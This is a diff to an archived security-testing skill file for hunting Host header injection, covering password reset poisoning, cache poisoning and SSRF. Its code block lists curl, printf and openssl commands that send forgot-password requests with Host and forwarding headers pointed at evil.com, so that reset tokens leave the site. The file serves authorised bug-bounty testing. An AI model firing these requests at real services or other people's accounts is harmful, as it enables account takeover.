@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/hunt-host-header/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/hunt-host-header/SKILL.md on 2026-10-21 -->
+
 ---
 name: hunt-host-header
 description: "Hunt Host Header Injection — password reset poisoning → ATO, web cache poisoning via unkeyed Host/X-Forwarded-Host, routing-based SSRF (Host picks upstream → cloud metadata/internal services), path-override SSRF/ACL-bypass (X-Original-URL/X-Rewrite-URL), OAuth redirect_uri/issuer poisoning, and absolute-URL link poisoning in emails. High to Critical when it reaches ATO or mass cache poisoning. Built on public Host-header research (PortSwigger 'Practical web cache poisoning' + James Kettle, and the classic password-reset-poisoning class). Use on any forgot-password flow, CDN/reverse-proxy-fronted app, OAuth/OIDC endpoint, or absolute-URL-in-email feature."
@@ -9,6 +11,9 @@ license: MIT
 category: redteam
 tags: [host-header, hunt, redteam]
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/hunt-host-header`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-host-header/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/hunt-host-header`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-host-header/…')`，不要相对 `references/legacy/` 解析。
 
@@ -89,31 +94,31 @@ X-Original-URL       X-Rewrite-URL         X-Override-URL   (path-override class
 curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
   -H "Host: evil.com" \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>"}'
+  -d '{"email":"your-test-account@target.com"}'
 
 # 1b. X-Forwarded-Host (behind reverse proxy that trusts it)
 curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
   -H "Host: $TARGET" \
   -H "X-Forwarded-Host: evil.com" \
-  -d "email=<EMAIL-REDACTED>"
+  -d "email=your-test-account@target.com"
 
 # 1c. Host + X-Forwarded-Host combo, and X-Host
 curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
   -H "Host: $TARGET" -H "X-Host: evil.com" \
-  -d "email=<EMAIL-REDACTED>"
+  -d "email=your-test-account@target.com"
 
 # 1d. Dual-Host / Host override smuggling: some stacks read the SECOND Host
-printf 'POST /forgot-password HTTP/1.1\r\nHost: %s\r\nHost: evil.com\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 33\r\nConnection: close\r\n\r\nemail=<EMAIL-REDACTED>' "$TARGET" \
+printf 'POST /forgot-password HTTP/1.1\r\nHost: %s\r\nHost: evil.com\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 33\r\nConnection: close\r\n\r\nemail=your-test-account@target.com' "$TARGET" \
   | openssl s_client -quiet -connect $TARGET:443 2>/dev/null
 
 # 1e. Absolute-URL injection: keep real Host, append attacker host so the
 #     reset link becomes https://TARGET.evil.com/... or routes the token out
 curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
-  -H "Host: $TARGET.evil.com" -d "email=<EMAIL-REDACTED>"
+  -H "Host: $TARGET.evil.com" -d "email=your-test-account@target.com"
 
 # 1f. Trailing-port / userinfo confusion (parsers that split on : or @)
 curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
-  -H "Host: $TARGET:<EMAIL-REDACTED>" -d "email=<EMAIL-REDACTED>"
+  -H "Host: $TARGET:1@evil.com" -d "email=your-test-account@target.com"
 ```
 
 **Confirm:** open the reset email *in your own test inbox* and read the link host. The token must
